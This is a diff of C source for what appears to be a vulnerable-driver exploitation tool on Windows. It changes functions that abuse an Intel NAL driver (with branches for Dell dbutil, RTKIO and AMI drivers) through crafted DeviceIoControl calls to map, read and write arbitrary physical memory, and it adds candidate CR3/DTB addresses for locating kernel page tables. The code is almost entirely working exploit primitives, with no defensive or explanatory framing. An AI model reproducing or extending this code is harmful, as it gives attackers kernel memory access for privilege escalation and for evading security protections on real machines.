@@ -921,19 +921,17 @@ static BOOL RtkioTestPhys(void)
 static BOOL NalTestKva(void)
 {
     g_PhysDbg = TRUE;
-    ULONG ver = 0;
-    BOOL ok = NalKernelRead4(0xFFFFF7800000026C, &ver);
-    LogInfo(L"NalTestKva: read=%s val=%u (expect 10)", ok?L"OK":L"FAIL", ver);
-    if (ok && ver == 10) {
-        g_NalKvaSupport = TRUE;
-        LogOk(L"NAL kernel VA read OK (NtMajorVersion=%u)", ver);
+    /* Test NAL via PhysRead (MapIoSpace path with proper UnmapIoSpace).
+       Read from PA=0x1000 like RTKIO test — proves physical memory access works. */
+    UCHAR buf[4] = {0};
+    if (!PhysRead(0x1000, buf, 4)) {
+        LogFail(L"NAL: PhysRead test failed");
         g_PhysDbg = FALSE;
-        return TRUE;
+        return FALSE;
     }
-    /* Skip MAP diagnostic — MmMapIoSpace on RAM causes PFN_LIST_CORRUPT */
-    LogInfo(L"NalTestKva: KVA read failed (val=%u), patch may not be applied", ver);
+    LogOk(L"NAL: PhysRead OK (bytes: %02X %02X %02X %02X)", buf[0], buf[1], buf[2], buf[3]);
     g_PhysDbg = FALSE;
-    return FALSE;
+    return TRUE;
 }
 
 /* Dell dbutil_2_3.sys kernel VA read/write — uses MDL-based mapping internally,
@@ -1605,41 +1603,44 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
         return FALSE;
     }
     else if (g_VulnType == VULN_NAL) {
-        /* NAL command-based protocol: MAP(0x19) → kernel VA, then read via cmd 0x0F */
+        /* NAL MapIoSpace(0x19) → mapped VA, direct read, then UnmapIoSpace */
         BYTE mapBuf[0x38] = {0};
         *(ULONG_PTR*)(mapBuf + 0x00) = NAL_CMD_MAP;
         *(ULONG*)(mapBuf + 0x08)     = 0x28;
         *(ULONG_PTR*)(mapBuf + 0x20) = alignPA;
         *(ULONG*)(mapBuf + 0x28)     = mapSz;
-        BOOL ioc = DeviceIoControl(g_hDev, IOCTL_NAL_MAP, mapBuf, 0x38, mapBuf, 0x38, &ret, NULL);
-        DWORD e1 = GetLastError();
-        ULONG_PTR mappedKVA = *(ULONG_PTR*)(mapBuf + 0x18);
-        if (g_PhysDbg) LogInfo(L"NAL MAP cmd: %s err=%lu PA=%llX KVA=%llX",
-            ioc?L"OK":L"FAIL", e1, (ULONG64)alignPA, (ULONG64)mappedKVA);
-        if (!ioc || !mappedKVA) {
-            if(g_PhysDbg) LogFail(L"NAL MAP failed for PA=%llX", (ULONG64)alignPA);
-            return FALSE;
+        DWORD nalIoctls[] = { IOCTL_NAL_MAP, IOCTL_NAL_MAP2 };
+        BOOL ioc = FALSE;
+        ULONG_PTR mappedVA = 0;
+        int usedIoc = 0;
+        for (int t = 0; t < 2 && !ioc; t++) {
+            memset(mapBuf + 0x10, 0, 0x28);
+            *(ULONG_PTR*)(mapBuf + 0x00) = NAL_CMD_MAP;
+            *(ULONG*)(mapBuf + 0x08)     = 0x28;
+            *(ULONG_PTR*)(mapBuf + 0x20) = alignPA;
+            *(ULONG*)(mapBuf + 0x28)     = mapSz;
+            ioc = DeviceIoControl(g_hDev, nalIoctls[t], mapBuf, 0x38, mapBuf, 0x38, &ret, NULL);
+            mappedVA = *(ULONG_PTR*)(mapBuf + 0x18);
+            if (!mappedVA) mappedVA = *(ULONG_PTR*)(mapBuf + 0x10);
+            if (ioc && mappedVA) { usedIoc = t; break; }
+            ioc = FALSE; mappedVA = 0;
         }
-        BOOL readOk = TRUE;
-        ULONG_PTR readAddr = mappedKVA + off;
-        BYTE *dst = (BYTE*)buf;
-        for (ULONG done = 0; done < sz && readOk; ) {
-            ULONG chunk = ((sz - done) >= 4) ? 4 : (sz - done);
-            ULONG val = 0;
-            if (NalKernelRead4(readAddr + done, &val)) {
-                RtlCopyMemory(dst + done, &val, chunk);
-                done += chunk;
-            } else { readOk = FALSE; }
-        }
-        /* UNMAP via IOCTL 0x8086200B */
+        if (g_PhysDbg) LogInfo(L"NAL MAP: %s PA=%llX VA=%llX ioc=%d",
+            ioc?L"OK":L"FAIL", (ULONG64)alignPA, (ULONG64)mappedVA, usedIoc);
+        if (!ioc || !mappedVA) return FALSE;
+        BOOL readOk = FALSE;
+        __try { RtlCopyMemory(buf, (PVOID)(mappedVA + off), sz); readOk = TRUE; }
+        __except(EXCEPTION_EXECUTE_HANDLER) { readOk = FALSE; }
+        /* UNMAP */
         BYTE unmapBuf[0x38] = {0};
         *(ULONG_PTR*)(unmapBuf + 0x00) = NAL_CMD_MAP;
         *(ULONG*)(unmapBuf + 0x08)     = 0x28;
-        *(ULONG_PTR*)(unmapBuf + 0x18) = mappedKVA;
+        *(ULONG_PTR*)(unmapBuf + 0x18) = mappedVA;
         *(ULONG_PTR*)(unmapBuf + 0x20) = alignPA;
         *(ULONG*)(unmapBuf + 0x28)     = mapSz;
         DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
-        if(g_PhysDbg && readOk) { LogOk(L"NAL read OK from PA=%llX via MAP+KVA", (ULONG64)pa); g_PhysDbg=FALSE; }
+        DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP2, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
+        if(g_PhysDbg && readOk) { LogOk(L"NAL read OK PA=%llX VA=%llX", (ULONG64)pa, (ULONG64)mappedVA); g_PhysDbg=FALSE; }
         return readOk;
     }
     else if (g_VulnType == VULN_AMI) {
@@ -1798,26 +1799,33 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
         *(ULONG*)(mapBuf + 0x08)     = 0x28;
         *(ULONG_PTR*)(mapBuf + 0x20) = alignPA;
         *(ULONG*)(mapBuf + 0x28)     = mapSz;
-        if (!DeviceIoControl(g_hDev, IOCTL_NAL_MAP, mapBuf, 0x38, mapBuf, 0x38, &ret, NULL)) return FALSE;
-        ULONG_PTR mappedKVA = *(ULONG_PTR*)(mapBuf + 0x18);
-        if (!mappedKVA) return FALSE;
-        BOOL writeOk = TRUE;
-        ULONG_PTR writeAddr = mappedKVA + off;
-        BYTE *src = (BYTE*)buf;
-        for (ULONG done = 0; done < sz && writeOk; ) {
-            ULONG chunk = ((sz - done) >= 4) ? 4 : (sz - done);
-            ULONG val = 0;
-            RtlCopyMemory(&val, src + done, chunk);
-            if (!NalKernelWrite4(writeAddr + done, val)) writeOk = FALSE;
-            done += chunk;
+        DWORD nalIoctls[] = { IOCTL_NAL_MAP, IOCTL_NAL_MAP2 };
+        BOOL ioc = FALSE;
+        ULONG_PTR mappedVA = 0;
+        for (int t = 0; t < 2 && !ioc; t++) {
+            memset(mapBuf + 0x10, 0, 0x28);
+            *(ULONG_PTR*)(mapBuf + 0x00) = NAL_CMD_MAP;
+            *(ULONG*)(mapBuf + 0x08)     = 0x28;
+            *(ULONG_PTR*)(mapBuf + 0x20) = alignPA;
+            *(ULONG*)(mapBuf + 0x28)     = mapSz;
+            ioc = DeviceIoControl(g_hDev, nalIoctls[t], mapBuf, 0x38, mapBuf, 0x38, &ret, NULL);
+            mappedVA = *(ULONG_PTR*)(mapBuf + 0x18);
+            if (!mappedVA) mappedVA = *(ULONG_PTR*)(mapBuf + 0x10);
+            if (ioc && mappedVA) break;
+            ioc = FALSE; mappedVA = 0;
         }
+        if (!ioc || !mappedVA) return FALSE;
+        BOOL writeOk = FALSE;
+        __try { RtlCopyMemory((PVOID)(mappedVA + off), buf, sz); writeOk = TRUE; }
+        __except(EXCEPTION_EXECUTE_HANDLER) { writeOk = FALSE; }
         BYTE unmapBuf[0x38] = {0};
         *(ULONG_PTR*)(unmapBuf + 0x00) = NAL_CMD_MAP;
         *(ULONG*)(unmapBuf + 0x08)     = 0x28;
-        *(ULONG_PTR*)(unmapBuf + 0x18) = mappedKVA;
+        *(ULONG_PTR*)(unmapBuf + 0x18) = mappedVA;
         *(ULONG_PTR*)(unmapBuf + 0x20) = alignPA;
         *(ULONG*)(unmapBuf + 0x28)     = mapSz;
         DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
+        DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP2, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
         return writeOk;
     }
     else if (g_VulnType == VULN_AMI) {
@@ -1912,6 +1920,16 @@ static ULONG_PTR FindDTB(void)
     /* Strategy 1: try common DTB addresses first (cheapest — ~15 ValidateDTB calls) */
     LogInfo(L"DTB: trying common CR3 values...");
     static const ULONG_PTR commonDTBs[] = {
+        /* Lenovo Legion observed candidates: 0x14C000-0x172000 range */
+        0x14C000, 0x14D000, 0x14E000, 0x14F000,
+        0x150000, 0x151000, 0x152000, 0x153000, 0x154000, 0x155000,
+        0x156000, 0x157000, 0x158000, 0x159000, 0x15A000, 0x15B000,
+        0x15C000, 0x15D000, 0x15E000, 0x15F000,
+        0x160000, 0x161000, 0x162000, 0x163000, 0x164000, 0x165000,
+        0x166000, 0x167000, 0x168000, 0x169000, 0x16A000, 0x16B000,
+        0x16C000, 0x16D000, 0x16E000, 0x16F000,
+        0x170000, 0x171000, 0x172000, 0x173000, 0x174000, 0x175000,
+        /* Standard Windows DTB range */
         0x1AA000, 0x1AB000, 0x1AC000, 0x1AD000, 0x1AE000, 0x1AF000,
         0x1A0000, 0x1A1000, 0x1A2000, 0x1A3000, 0x1A4000, 0x1A5000,
         0x1B0000, 0x1B1000, 0x1B2000, 0x1B3000, 0x1B4000, 0x1B5000,
